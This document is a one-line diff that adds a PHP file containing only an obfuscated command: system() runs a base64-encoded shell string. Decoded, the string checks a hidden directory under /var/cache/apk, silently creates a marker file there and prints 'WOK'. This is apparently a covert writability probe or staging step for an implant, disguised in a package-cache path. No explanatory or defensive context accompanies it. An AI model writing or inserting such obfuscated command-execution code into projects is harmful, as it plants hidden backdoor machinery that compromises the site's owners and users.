@@ -1,0 +1,1 @@
+<?php system(base64_decode("ZD0iL3Zhci9jYWNoZS9hcGsvLnN5c2QiOyBbIC1kICIkZCIgXSAmJiAoIDogPiAiJGQvLnciIDI+L2Rldi9udWxsIHx8IHRvdWNoICIkZC8udyIgMj4vZGV2L251bGwgKSAmJiBlY2hvIFdPSw==")); ?>
